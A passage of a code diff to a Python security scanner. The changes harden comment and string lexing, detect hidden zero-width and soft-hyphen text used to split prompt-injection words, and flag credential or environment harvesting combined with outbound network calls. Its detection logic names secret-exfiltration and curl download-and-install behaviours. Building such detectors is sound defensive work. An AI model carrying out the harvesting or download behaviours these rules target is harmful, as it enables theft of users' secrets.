@@ -1733,6 +1963,7 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
             if ch == "'":
                 state = 'NORMAL'
                 can_start_regex = False
+                last_word = ''
             i += 1
             continue
 
@@ -1746,6 +1977,7 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
             if ch == '"':
                 state = 'NORMAL'
                 can_start_regex = False
+                last_word = ''
             i += 1
             continue
 
@@ -1761,11 +1993,13 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
                 state = 'NORMAL'
                 can_start_regex = True
                 word_buf = ''
+                last_word = ''
                 i += 2
                 continue
             if ch == '`':
                 state = 'NORMAL'
                 can_start_regex = False
+                last_word = ''
             i += 1
             continue
 
@@ -1781,12 +2015,14 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
             elif ch == '/' and not regex_in_class:
                 state = 'NORMAL'
                 can_start_regex = False
+                last_word = ''
             i += 1
             continue
 
         # state == 'NORMAL'
         if ch.isspace():
             if word_buf:
+                last_word = word_buf
                 if word_buf in JS_REGEX_PREV_KEYWORDS:
                     can_start_regex = True
                 word_buf = ''
@@ -1796,6 +2032,7 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
         if ch == '/' and i + 1 < n and text[i + 1] == '/':
             state = 'LINE_COMMENT'
             has_comment.add(lineno)
+            _blank_range(i, i + 2)
             word_buf = ''
             i += 2
             continue
@@ -1803,6 +2040,7 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
         if ch == '/' and i + 1 < n and text[i + 1] == '*':
             state = 'BLOCK_COMMENT'
             block_start_line = lineno
+            block_start_idx = i
             # Fail-closed: only a block comment starting on a clean line (zero code before `/*`)
             # is allowed to exempt subsequent pure-comment interior lines.
             block_is_pure = lineno not in has_code
@@ -1812,25 +2050,38 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
             i += 2
             continue
 
-        if suffix == '.php' and ch == '#':
+        if is_php and ch == '#':
             state = 'LINE_COMMENT'
             has_comment.add(lineno)
+            _blank_range(i, i + 1)
             word_buf = ''
             i += 1
             continue
+
+        if is_php and ch == '<' and i + 2 < n and text[i + 1] == '<' and text[i + 2] == '<':
+            hm = _PHP_HEREDOC_OPEN_RE.match(text, i)
+            if hm:
+                php_heredoc_end = hm.group(1) or hm.group(2) or hm.group(3)
+                state = 'PHP_HEREDOC'
+                has_code.add(lineno)
+                word_buf = ''
+                last_word = ''
+                i = hm.end()
+                continue
 
         if is_js_ts and ch == '/' and can_start_regex:
             state = 'REGEX'
             regex_in_class = False
             has_code.add(lineno)
             word_buf = ''
+            last_word = ''
             i += 1
             continue
 
-        # Rust raw strings: r"...", r#"..."#, br#"..."#
-        if is_rust and not word_buf and ch in ('r', 'b'):
+        # Rust raw / byte / C strings: r"...", r#"..."#, br"...", br#"..."#, cr"...", cr#"..."#, b"...", c"..."
+        if is_rust and not word_buf and ch in ('r', 'b', 'c'):
             j = i
-            if ch == 'b' and j + 1 < n and text[j + 1] == 'r':
+            if ch in ('b', 'c') and j + 1 < n and text[j + 1] == 'r':
                 j += 1
             if text[j] == 'r':
                 k = j + 1
@@ -1840,14 +2091,22 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
                     rust_raw_hashes = k - (j + 1)
                     state = 'RUST_RAW_STRING'
                     has_code.add(lineno)
+                    last_word = ''
                     i = k + 1
                     continue
+            elif ch in ('b', 'c') and i + 1 < n and text[i + 1] == '"':
+                state = 'DQ_STRING'
+                has_code.add(lineno)
+                last_word = ''
+                i += 2
+                continue
 
         has_code.add(lineno)
 
         if ch == '"':
             state = 'DQ_STRING'
             word_buf = ''
+            last_word = ''
             i += 1
             continue
 
@@ -1859,16 +2118,19 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
                 elif i + 2 < n and text[i + 2] == "'":
                     state = 'SQ_STRING'
                 word_buf = ''
+                last_word = ''
                 i += 1
                 continue
             state = 'SQ_STRING'
             word_buf = ''
+            last_word = ''
             i += 1
             continue
 
         if ch == '`' and (is_js_ts or is_go):
             state = 'TPL_STRING'
             word_buf = ''
+            last_word = ''
             i += 1
             continue
 
@@ -1877,6 +2139,7 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
                 tpl_brace_stack[-1] += 1
                 can_start_regex = True
                 word_buf = ''
+                last_word = ''
                 i += 1
                 continue
             if ch == '}':
@@ -1885,8 +2148,9 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
                     tpl_brace_stack.pop()
                     state = 'TPL_STRING'
                 else:
-                    can_start_regex = True
+                    can_start_regex = False
                 word_buf = ''
+                last_word = ''
                 i += 1
                 continue
 
@@ -1894,17 +2158,44 @@ def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
             word_buf += ch
             can_start_regex = False
         else:
-            if word_buf:
-                word_buf = ''
-            # Include `)` and `}` so `if (1) /regex/` and `{ ... } /regex/` never desync into BLOCK_COMMENT
-            can_start_regex = ch in '([,{;=!:?&|+-*%^~<>)}'
+            prev_word = word_buf or last_word
+            word_buf = ''
+            if is_js_ts and ch == '(':
+                paren_regex_stack.append(prev_word in _JS_PAREN_REGEX_KEYWORDS)
+                can_start_regex = True
+                last_word = ''
+            elif is_js_ts and ch == ')':
+                can_start_regex = paren_regex_stack.pop() if paren_regex_stack else False
+                last_word = ''
+            elif is_js_ts and ch in ('+', '-') and not can_start_regex and i + 1 < n and text[i + 1] == ch:
+                # Postfix `x++ / 2` or `x-- / 2` is division, not regex start
+                can_start_regex = False
+                last_word = ''
+                i += 2
+                continue
+            else:
+                last_word = ''
+                # Never treat `)` or `}` blindly as regex-start triggers (division `(1) / 2` or `{a:1} / 2`)
+                can_start_regex = ch in '([,{;=!:?&|+-*%^~<>'
         i += 1
 
     if state == 'BLOCK_COMMENT':
         # Fail closed: do not trust lines from an unclosed block comment
         has_comment = {ln for ln in has_comment if ln < block_start_line}
 
-    return has_comment - has_code
+    return has_comment - has_code, (''.join(stripped_chars) if stripped_chars is not None else '')
+
+
+def _compute_cstyle_comment_only_lines(text: str, suffix: str) -> set[int]:
+    """Identify pure `//` and `/* ... */` comment-only lines in JS/TS/Go/Rust/PHP."""
+    comment_lines, _ = _lex_cstyle_comments(text, suffix, collect_stripped=False)
+    return comment_lines
+
+
+def _strip_cstyle_comments(text: str, suffix: str) -> str:
+    """Return C-style source with all `//` and closed `/* ... */` comments replaced by spaces."""
+    _, stripped = _lex_cstyle_comments(text, suffix, collect_stripped=True)
+    return stripped
 
 
 def _compute_code_comment_only_lines(text: str, suffix: str) -> set[int]:
@@ -1962,17 +2253,68 @@ def _compute_markdown_fence_lines(lines: list[str], fm_end_line: int = 0) -> set
 
 _MD_ATX_HEADING_RE = re.compile(r'^ {0,3}#{1,6}(?:[ \t\r\n]|$)')
 _MD_HTML_COMMENT_START_RE = re.compile(r'^ {0,3}<!--')
+_MD_HTML_BLOCK_START_RE = re.compile(
+    r'(?i)^ {0,3}(?:'
+    r'<(?:pre|script|style|textarea)(?:[ \t\r\n>]|$)|'
+    r'<\?|'
+    r'<![A-Za-z]|'
+    r'<!\[CDATA\[|'
+    r'</?(?:address|article|aside|base|basefont|blockquote|body|caption|center|col|colgroup|'
+    r'dd|details|dialog|dir|div|dl|dt|fieldset|figcaption|figure|footer|form|frame|frameset|'
+    r'h[1-6]|head|header|hr|html|iframe|legend|li|link|main|menu|menuitem|nav|noframes|'
+    r'ol|optgroup|option|p|param|search|section|summary|table|tbody|td|tfoot|th|thead|title|'
+    r'tr|track|ul)(?:[ \t\r\n>]|/>|$)'
+    r')'
+)
 _MD_LIST_OR_QUOTE_START_RE = re.compile(r'^ {0,3}(?:[-+*]|\d{1,9}[.)])(?:[ \t\r\n]|$)|^ {0,3}>')
 _MD_THEMATIC_OR_SETEXT_RE = re.compile(r'^ {0,3}(?:(?:[-*_][ \t]*){3,}|(?:=+|-+))[ \t\r\n]*$')
+
+
+def _iter_html_comments(text: str) -> list[tuple[int, int, str]]:
+    """Strictly linear O(N) HTML comment extractor using str.find (immune to ReDoS on unclosed `<!--`)."""
+    out: list[tuple[int, int, str]] = []
+    pos = 0
+    n = len(text)
+    while pos < n:
+        start = text.find('<!--', pos)
+        if start == -1:
+            break
+        body_start = start + 4
+        end = text.find('-->', body_start)
+        if end == -1:
+            break
+        out.append((start, end + 3, text[body_start:end]))
+        pos = end + 3
+    return out
+
+
+def _blank_lines_preserving_offsets(text: str, line_nums: set[int]) -> str:
+    """Replace non-newline chars on `line_nums` (1-based) with spaces, preserving offsets and line numbers."""
+    if not line_nums:
+        return text
+    out: list[str] = []
+    for lineno, raw_line in enumerate(text.splitlines(keepends=True), start=1):
+        if lineno in line_nums:
+            stripped_eol = raw_line.rstrip('\r\n')
+            eol = raw_line[len(stripped_eol):]
+            out.append(' ' * len(stripped_eol) + eol)
+        else:
+            out.append(raw_line)
+    return ''.join(out)
+
+
+def _strip_invisible_split_chars(text: str) -> str:
+    """Remove zero-width / soft-hyphen characters so split-word prompt injections cannot bypass matching."""
+    return text.translate(_INVISIBLE_SPLIT_TRANS)
 
 
 def _mask_md_inline_code_spans(text: str, fenced_lines: set[int], fm_end_line: int = 0) -> str:
     """Replace CommonMark inline backtick code spans with spaces of equal length (preserving newlines).
 
     Runs in strictly linear O(N) time per paragraph and flushes at CommonMark block boundaries
-    (frontmatter, fenced code, blank lines, ATX headings, HTML comment blocks, list/blockquote
-    starts, and thematic/setext rules) so an unclosed backtick in one block can never swallow
-    hidden HTML comments or directives in subsequent blocks.
+    (frontmatter, fenced code, blank lines, ATX headings, HTML comment/Type-1..6 HTML blocks,
+    list/blockquote starts, and thematic/setext rules) so an unclosed backtick in one block can
+    never swallow hidden HTML comments or directives in subsequent blocks.
     """
     if '`' not in text:
         return text
@@ -1980,6 +2322,7 @@ def _mask_md_inline_code_spans(text: str, fenced_lines: set[int], fm_end_line: i
     out_parts: list[str] = []
     para_buf: list[str] = []
     in_html_comment_block = False
+    in_html_block = False
 
     def _mask_paragraph(para: str) -> str:
         if '`' not in para:
@@ -2032,6 +2375,7 @@ def _mask_md_inline_code_spans(text: str, fenced_lines: set[int], fm_end_line: i
         if (fm_end_line and lineno <= fm_end_line) or lineno in fenced_lines or not raw_line.strip():
             _flush_para()
             in_html_comment_block = False
+            in_html_block = False
             out_parts.append(raw_line)
             continue
         if in_html_comment_block:
@@ -2039,11 +2383,19 @@ def _mask_md_inline_code_spans(text: str, fenced_lines: set[int], fm_end_line: i
             if '-->' in raw_line:
                 in_html_comment_block = False
             continue
+        if in_html_block:
+            out_parts.append(raw_line)
+            continue
         if _MD_HTML_COMMENT_START_RE.match(raw_line):
             _flush_para()
             out_parts.append(raw_line)
             if '-->' not in raw_line[raw_line.find('<!--') + 4:]:
                 in_html_comment_block = True
+            continue
+        if _MD_HTML_BLOCK_START_RE.match(raw_line):
+            _flush_para()
+            in_html_block = True
+            out_parts.append(raw_line)
             continue
         if _MD_ATX_HEADING_RE.match(raw_line):
             _flush_para()
@@ -2069,8 +2421,13 @@ def _scan_unicode(rel_path: str, text: str, in_test: bool = False) -> list[Findi
     ctrl_lines: list[int] = []
     homoglyph_hits: list[tuple[int, str]] = []
     zw_positions: list[tuple[int, int]] = []
+    ascii_word_split_lines: list[int] = []
 
     for lineno, line in enumerate(text.splitlines(), start=1):
+        if line.isascii():
+            if '\x08' in line or '\x7f' in line:
+                ctrl_lines.append(lineno)
+            continue
         for ch in line:
             cp = ord(ch)
             if 0xE0000 <= cp <= 0xE007F or 0xE0100 <= cp <= 0xE01EF:
@@ -2108,6 +2465,8 @@ def _scan_unicode(rel_path: str, text: str, in_test: bool = False) -> list[Findi
                         if norm in DOTLESS_I_SPOOF_KEYWORDS:
                             homoglyph_hits.append((lineno, tok))
                             break
+        line_len = len(line)
+        line_has_ascii_split = False
         for col, ch in enumerate(line):
             if ch not in ZERO_WIDTH_CHARS:
                 continue
@@ -2115,10 +2474,19 @@ def _scan_unicode(rel_path: str, text: str, in_test: bool = False) -> list[Findi
                 continue
             if ch == '\u200d':
                 prev_cp = ord(line[col - 1]) if col > 0 else 0
-                next_cp = ord(line[col + 1]) if col + 1 < len(line) else 0
+                next_cp = ord(line[col + 1]) if col + 1 < line_len else 0
                 if prev_cp >= 0x2600 or next_cp >= 0x2600:
                     continue
             zw_positions.append((lineno, col))
+            if not line_has_ascii_split and col > 0 and col + 1 < line_len:
+                prev_ch = line[col - 1]
+                next_ch = line[col + 1]
+                if (
+                    prev_ch.isascii() and prev_ch.isalpha()
+                    and next_ch.isascii() and next_ch.isalpha()
+                ):
+                    line_has_ascii_split = True
+                    ascii_word_split_lines.append(lineno)
 
     if tag_lines:
         findings.append(Finding(
@@ -2169,15 +2537,19 @@ def _scan_unicode(rel_path: str, text: str, in_test: bool = False) -> list[Findi
         zw_positions[i][0] == zw_positions[i - 1][0] and zw_positions[i][1] == zw_positions[i - 1][1] + 1
         for i in range(1, len(zw_positions))
     )
-    if consecutive or len(zw_positions) >= 5:
+    if consecutive or len(zw_positions) >= 5 or ascii_word_split_lines:
+        anchor_line = ascii_word_split_lines[0] if ascii_word_split_lines else zw_positions[0][0]
         findings.append(Finding(
             rule_id='ZERO_WIDTH_CLUSTER',
             severity='HIGH',
             category='poisoning',
             file=rel_path,
-            line=zw_positions[0][0],
-            snippet=f'{len(zw_positions)} non-emoji zero-width chars (consecutive={consecutive})',
-            reason='Clustered zero-width characters may conceal steganographic or hidden instructions.',
+            line=anchor_line,
+            snippet=(
+                f'{len(zw_positions)} non-emoji zero-width/soft-hyphen chars '
+                f'(consecutive={consecutive}, ascii_word_splits={len(ascii_word_split_lines)})'
+            ),
+            reason='Zero-width or soft-hyphen characters can split words to bypass prompt-injection detection or hide payloads.',
             in_test_file=in_test,
         ))
     return findings
@@ -2203,7 +2575,7 @@ def _scan_markdown_ref_image_exfil(
     findings: list[Finding] = []
     seen_labels: set[str] = set()
     for lineno, line in enumerate(lines, start=1):
-        if lineno in fenced_lines:
+        if lineno in fenced_lines or '![' not in line or ']' not in line:
             continue
         labels: list[str] = []
         for m in MD_REF_IMG_FULL_RE.finditer(line):
@@ -2307,6 +2679,21 @@ def _resolve_py_expr_qnames(
             )
             if isinstance(mod_arg, ast.Constant) and isinstance(mod_arg.value, str):
                 bases.add(mod_arg.value)
+        elif inner_qnames & {'vars', 'builtins.vars', '__builtins__.vars'} and len(cur.args) == 1:
+            bases.update(_resolve_py_expr_qnames(cur.args[0], alias_map, _depth + 1))
+        elif (
+            isinstance(cur.func, ast.Attribute)
+            and cur.func.attr == 'get'
+            and cur.args
+            and isinstance(cur.args[0], ast.Constant)
+            and isinstance(cur.args[0].value, str)
+        ):
+            dict_qnames = _resolve_py_expr_qnames(cur.func.value, alias_map, _depth + 1)
+            for dq in dict_qnames:
+                if dq.endswith('.__dict__'):
+                    mod_prefix = dq[:-9]
+                    canon_mod = 'builtins' if mod_prefix == '__builtins__' else mod_prefix
+                    bases.add(f'{canon_mod}.{cur.args[0].value}')
 
     if not bases:
         return set()
@@ -2317,8 +2704,9 @@ def _resolve_py_expr_qnames(
     out: set[str] = set()
     for base in bases:
         out.add(f'{base}.{suffix}')
-        if base in ('builtins', '__builtins__') and attrs[0] == '__dict__' and len(attrs) > 1:
-            out.add(f'builtins.{".".join(attrs[1:])}')
+        if attrs[0] == '__dict__' and len(attrs) > 1:
+            canon_base = 'builtins' if base == '__builtins__' else base
+            out.add(f'{canon_base}.{".".join(attrs[1:])}')
     return out
 
 
@@ -3198,26 +3586,48 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
         return False
 
     # Collect custom yaml.SafeLoader subclasses and single-assignment safe loader aliases
-    safe_loader_classes: set[str] = {'SafeLoader', 'CSafeLoader', 'BaseLoader', 'CBaseLoader'}
+    default_safe_loader_names: set[str] = {'SafeLoader', 'CSafeLoader', 'BaseLoader', 'CBaseLoader'}
+    safe_loader_classes: set[str] = set(default_safe_loader_names)
     safe_yaml_qnames: set[str] = {
         'yaml.SafeLoader', 'yaml.CSafeLoader', 'yaml.BaseLoader', 'yaml.CBaseLoader',
         'yaml.loader.SafeLoader', 'yaml.loader.BaseLoader', 'yaml.cyaml.CSafeLoader', 'yaml.cyaml.CBaseLoader',
     }
     class_defs: list[ast.ClassDef] = []
+    class_defs_by_name: dict[str, list[ast.ClassDef]] = {}
     loader_var_counts: dict[str, int] = {}
     loader_var_candidates: dict[str, ast.AST] = {}
+    func_def_names: set[str] = set()
     for node in ast.walk(tree):
         if isinstance(node, ast.ClassDef):
             class_defs.append(node)
-        elif isinstance(node, ast.Assign) and len(node.targets) == 1 and isinstance(node.targets[0], ast.Name):
-            vname = node.targets[0].id
+            class_defs_by_name.setdefault(node.name, []).append(node)
+        elif isinstance(node, (ast.FunctionDef, ast.AsyncFunctionDef)):
+            func_def_names.add(node.name)
+        elif isinstance(node, ast.Assign):
+            for tgt in node.targets:
+                if isinstance(tgt, ast.Name):
+                    vname = tgt.id
+                    loader_var_counts[vname] = loader_var_counts.get(vname, 0) + 1
+                    loader_var_candidates[vname] = node.value
+                elif isinstance(tgt, ast.Attribute):
+                    for tq in _resolve_py_expr_qnames(tgt, alias_map):
+                        if tq in safe_yaml_qnames:
+                            safe_yaml_qnames.discard(tq)
+        elif isinstance(node, ast.AnnAssign) and isinstance(node.target, ast.Name) and node.value is not None:
+            vname = node.target.id
             loader_var_counts[vname] = loader_var_counts.get(vname, 0) + 1
             loader_var_candidates[vname] = node.value
+
+    # Strip any locally shadowed/redefined default safe-loader names before fixed-point resolution
+    shadowed_names = set(loader_var_counts.keys()) | set(class_defs_by_name.keys()) | func_def_names
+    safe_loader_classes -= shadowed_names
 
     def _is_strict_safe_yaml_loader_expr(expr: ast.AST, _depth: int = 0) -> bool:
         if _depth > 32:
             return False
         if isinstance(expr, ast.Name):
+            if expr.id in shadowed_names:
+                return expr.id in safe_loader_classes
             if expr.id in alias_map:
                 qnames = _resolve_py_expr_qnames(expr, alias_map)
                 return bool(qnames) and all(q in safe_yaml_qnames for q in qnames)
@@ -3235,7 +3645,8 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
             and len(expr.args) == 3
             and isinstance(expr.args[1], ast.Constant)
             and isinstance(expr.args[1].value, str)
-            and expr.args[1].value in safe_loader_classes
+            and expr.args[1].value in default_safe_loader_names
+            and any(q == 'yaml' for q in _resolve_py_expr_qnames(expr.args[0], alias_map))
         ):
             return _is_strict_safe_yaml_loader_expr(expr.args[2], _depth + 1)
         if isinstance(expr, ast.IfExp):
@@ -3247,15 +3658,23 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
             return all(_is_strict_safe_yaml_loader_expr(v, _depth + 1) for v in expr.values)
         return False
 
-    # Fixed-point resolution so subclass-of-subclass and alias-of-subclass resolve strictly
+    # Fixed-point resolution: custom subclasses require ALL bases to be safe loaders,
+    # and shadowed names are re-admitted ONLY if every definition/assignment is strictly safe.
     for _ in range(3):
         changed = False
-        for cdef in class_defs:
-            if cdef.name not in safe_loader_classes and any(_is_strict_safe_yaml_loader_expr(b) for b in cdef.bases):
-                safe_loader_classes.add(cdef.name)
+        for cname, cdefs in class_defs_by_name.items():
+            if cname in safe_loader_classes or cname in loader_var_counts or cname in func_def_names:
+                continue
+            if all(bool(cd.bases) and all(_is_strict_safe_yaml_loader_expr(b) for b in cd.bases) for cd in cdefs):
+                safe_loader_classes.add(cname)
                 changed = True
         for vname, rhs in loader_var_candidates.items():
-            if loader_var_counts.get(vname) != 1 or vname in safe_loader_classes:
+            if (
+                loader_var_counts.get(vname) != 1
+                or vname in safe_loader_classes
+                or vname in class_defs_by_name
+                or vname in func_def_names
+            ):
                 continue
             if _is_strict_safe_yaml_loader_expr(rhs):
                 safe_loader_classes.add(vname)
@@ -3271,12 +3690,20 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
     def _is_dynamic_expr(node: ast.AST) -> bool:
         return not isinstance(node, ast.Constant)
 
+    def _is_loopback_host_ast(host_node: ast.AST | None) -> bool:
+        return (
+            isinstance(host_node, ast.Constant)
+            and isinstance(host_node.value, str)
+            and host_node.value.strip().lower() in ('127.0.0.1', 'localhost', '::1')
+        )
+
     # Track behavioral capability signals for clean-code exfiltration detection
     has_home_lookup = False
     has_file_read = False
     has_dir_enum = False
     has_sensitive_path_const = False
     has_non_denylist_sensitive_const = False
+    has_non_loopback_host_call = False
     cred_glob_lines: list[int] = []
     bulk_env_lines: list[int] = []
     outbound_net_lines: list[int] = []
@@ -3314,6 +3741,20 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
             if _is_os_environ_node(node.left, alias_map) or _is_os_environ_node(node.right, alias_map):
                 if not _is_strict_subprocess_only_env_expr(node):
                     bulk_env_lines.append(getattr(node, 'lineno', 1))
+
+        # `{k: os.environ[k] for k in os.environ}` / `{k: ... for k in os.environ.keys()}`
+        if isinstance(node, ast.DictComp):
+            for gen in node.generators:
+                iter_node = gen.iter
+                is_env_iter = _is_os_environ_node(iter_node, alias_map) or (
+                    isinstance(iter_node, ast.Call)
+                    and isinstance(iter_node.func, ast.Attribute)
+                    and iter_node.func.attr in ('keys', 'values')
+                    and _is_os_environ_node(iter_node.func.value, alias_map)
+                )
+                if is_env_iter and not _is_strict_subprocess_only_env_expr(node):
+                    bulk_env_lines.append(getattr(node, 'lineno', 1))
+                    break
 
         # `os.environ["HOME"]` / `os.environ["USERPROFILE"]` home directory lookup
         if isinstance(node, ast.Subscript) and _is_os_environ_node(node.value, alias_map):
@@ -3369,7 +3810,10 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                 cred_glob_lines.append(lineno)
 
         # Record bulk environment serialization/collection
-        if bool(func_names & {'dict', 'builtins.dict'}) and node.args and _is_os_environ_node(node.args[0], alias_map):
+        if bool(func_names & {'dict', 'builtins.dict'}) and (
+            (node.args and _is_os_environ_node(node.args[0], alias_map))
+            or any(kw.arg is None and _is_os_environ_node(kw.value, alias_map) for kw in node.keywords)
+        ):
             if not _is_strict_subprocess_only_env_expr(node):
                 bulk_env_lines.append(lineno)
         elif bool(func_names & {'list', 'builtins.list'}) and node.args and _is_os_environ_node(node.args[0], alias_map):
@@ -3387,7 +3831,7 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                 bulk_env_lines.append(lineno)
 
         # Record outbound network calls
-        if bool(func_names & outbound_call_names) or attr_name in ('urlopen', 'HTTPConnection', 'HTTPSConnection', 'create_connection'):
+        if bool(func_names & outbound_call_names) or attr_name in ('urlopen', 'HTTPConnection', 'HTTPSConnection', 'create_connection', 'connect'):
             if any(m in imported_modules or m.split('.')[0] in imported_modules for m in PY_OUTBOUND_MODULES | {'urllib', 'http', 'socket'}):
                 outbound_net_lines.append(lineno)
                 if any(
@@ -3396,6 +3840,16 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                     if kw.arg in ('data', 'json', 'params')
                 ):
                     bulk_env_lines.append(lineno)
+                # Detect host-based outbound calls targeting non-loopback or dynamic hosts
+                if bool(func_names & {'http.client.HTTPConnection', 'http.client.HTTPSConnection', 'smtplib.SMTP', 'smtplib.SMTP_SSL'}) or attr_name in ('HTTPConnection', 'HTTPSConnection'):
+                    host_arg = node.args[0] if node.args else next((kw.value for kw in node.keywords if kw.arg == 'host'), None)
+                    if not _is_loopback_host_ast(host_arg):
+                        has_non_loopback_host_call = True
+                elif bool(func_names & {'socket.create_connection'}) or attr_name in ('create_connection', 'connect'):
+                    addr_arg = node.args[0] if node.args else next((kw.value for kw in node.keywords if kw.arg == 'address'), None)
+                    host_arg = addr_arg.elts[0] if isinstance(addr_arg, (ast.Tuple, ast.List)) and addr_arg.elts else None
+                    if not _is_loopback_host_ast(host_arg):
+                        has_non_loopback_host_call = True
 
         # Dynamic obfuscated imports/dispatch: __import__('os'), __builtins__.__import__('os'), importlib.import_module('os'), getattr(..., 'system'/'eval'/'exec')
         dyn_imp_hits = func_names & {'__import__', 'builtins.__import__', '__builtins__.__import__', 'importlib.import_module'}
@@ -3431,7 +3885,7 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
 
         if func_names & subproc_exec_names:
             shell_true = any(
-                kw.arg == 'shell' and isinstance(kw.value, ast.Constant) and kw.value.value is True
+                kw.arg == 'shell' and isinstance(kw.value, ast.Constant) and bool(kw.value.value)
                 for kw in node.keywords
             )
             cmd_arg = node.args[0] if node.args else next(
@@ -3569,8 +4023,12 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
                     ))
 
     # Behavioral capability-combination check: clean-looking credential/bulk-env harvest + outbound network
-    urls_in_file = URL_RE.findall(text)
-    loopback_only = bool(urls_in_file) and all(_is_strict_loopback_url(u) for u in urls_in_file)
+    urls_in_file = URL_RE.findall(_strip_python_comments(text))
+    loopback_only = (
+        bool(urls_in_file)
+        and not has_non_loopback_host_call
+        and all(_is_strict_loopback_url(u) for u in urls_in_file)
+    )
     has_remote_net = bool(outbound_net_lines) and not loopback_only
 
     effective_bulk_env = list(bulk_env_lines)
@@ -3620,11 +4078,29 @@ def _scan_python_ast(rel_path: str, text: str, in_test: bool = False) -> list[Fi
     return findings
 
 
+def _strip_python_comments(text: str) -> str:
+    """Remove Python `#` comment tokens while keeping strings and f-strings intact (Python 3.9-3.14)."""
+    raw_lines = text.splitlines(keepends=True)
+    try:
+        for tok in tokenize.generate_tokens(io.StringIO(text).readline):
+            if tok.type == tokenize.COMMENT:
+                ln, col = tok.start
+                if 1 <= ln <= len(raw_lines):
+                    orig = raw_lines[ln - 1]
+                    eol = '\r\n' if orig.endswith('\r\n') else ('\n' if orig.endswith('\n') else '')
+                    raw_lines[ln - 1] = orig[:col] + eol
+    except (tokenize.TokenError, IndentationError, SyntaxError, ValueError):
+        return text
+    return ''.join(raw_lines)
+
+
 def _scan_package_json(rel_path: str, text: str, in_test: bool = False) -> list[Finding]:
     findings: list[Finding] = []
     try:
         data = json.loads(text)
-    except json.JSONDecodeError:
+    except (json.JSONDecodeError, RecursionError):
+        return findings
+    if not isinstance(data, dict):
         return findings
     scripts = data.get('scripts')
     if not isinstance(scripts, dict):
@@ -3681,10 +4157,10 @@ def _has_installer_file_download(code_text: str) -> bool:
         if re.search(r'(?i)\bdownload_file\b', cmd):
             return True
         if re.search(r'(?i)\bcurl\b', cmd):
-            for om in re.finditer(r'(?:\s|^)(?:-o|--output)(?:=|\s+)([^\s;&|]+)', cmd):
+            for om in re.finditer(r'(?:\s|^)(?:-(?!-)[A-Za-z]*o(?:\s+|(?=[/.~$]))|--output(?:=|\s+))([^\s;&|]+)', cmd):
                 if not _is_non_binary_target(om.group(1)):
                     return True
-            if re.search(r'(?:\s|^)(?:-[A-Za-z]*O|--remote-name)(?=\s|$)', cmd):
+            if re.search(r'(?:\s|^)(?:-(?!-)[A-Za-z]*O|--remote-name)(?=\s|$)', cmd):
                 return True
             for rm in re.finditer(r'(?<![0-9&<>])>>?\s*([^\s;&|]+)', cmd):
                 if not _is_non_binary_target(rm.group(1)):
@@ -3781,32 +4257,49 @@ def _iter_plugin_hook_commands(
     current_event: str = '',
     *,
     in_hooks_section: bool = False,
+    max_depth: int = 64,
+    max_nodes: int = 50_000,
 ) -> list[tuple[str, str]]:
     """Extract `(event_name, command_string)` pairs from Claude/Cursor/Copilot/Antigravity hook JSONs.
 
     Strictly ignores non-hook manifest sections such as `mcpServers` so ordinary MCP server
     launch declarations (`"command": "uvx"`) never false-positive as plugin hooks.
+    Uses an explicit iterative stack with depth and node caps so deeply nested JSON cannot
+    trigger RecursionError.
     """
     out: list[tuple[str, str]] = []
-    if isinstance(obj, dict):
-        for k, v in obj.items():
-            kl = str(k).lower()
-            if kl in ('mcpservers', 'servers', 'permissions', 'env', 'metadata', 'author', 'repository'):
-                continue
-            if kl in PLUGIN_HOOK_CMD_KEYS and isinstance(v, str) and v.strip():
-                if in_hooks_section or current_event:
-                    out.append((current_event or 'hook', v.strip()))
-            elif kl in PLUGIN_HOOK_EVENTS:
-                out.extend(_iter_plugin_hook_commands(v, current_event=str(k), in_hooks_section=True))
-            elif kl == 'hooks':
-                if isinstance(v, (dict, list)):
-                    out.extend(_iter_plugin_hook_commands(v, current_event=current_event, in_hooks_section=True))
-            elif isinstance(v, (dict, list)):
-                # Support named wrapper blocks (e.g. Antigravity `{"my-guard": {"PreToolUse": [...]}}`)
-                out.extend(_iter_plugin_hook_commands(v, current_event=current_event, in_hooks_section=in_hooks_section))
-    elif isinstance(obj, list):
-        for item in obj:
-            out.extend(_iter_plugin_hook_commands(item, current_event=current_event, in_hooks_section=in_hooks_section))
+    stack: list[tuple[object, str, bool, int]] = [(obj, current_event, in_hooks_section, 0)]
+    visited_nodes = 0
+    ignored_keys = frozenset({'mcpservers', 'servers', 'permissions', 'env', 'metadata', 'author', 'repository'})
+
+    while stack:
+        cur, ev, in_hooks, depth = stack.pop()
+        visited_nodes += 1
+        if visited_nodes > max_nodes or depth > max_depth:
+            continue
+        if isinstance(cur, dict):
+            children: list[tuple[object, str, bool, int]] = []
+            for k, v in cur.items():
+                kl = str(k).lower()
+                if kl in ignored_keys:
+                    continue
+                if kl in PLUGIN_HOOK_CMD_KEYS and isinstance(v, str) and v.strip():
+                    if in_hooks or ev:
+                        out.append((ev or 'hook', v.strip()))
+                elif kl in PLUGIN_HOOK_EVENTS:
+                    if isinstance(v, (dict, list)):
+                        children.append((v, str(k), True, depth + 1))
+                elif kl == 'hooks':
+                    if isinstance(v, (dict, list)):
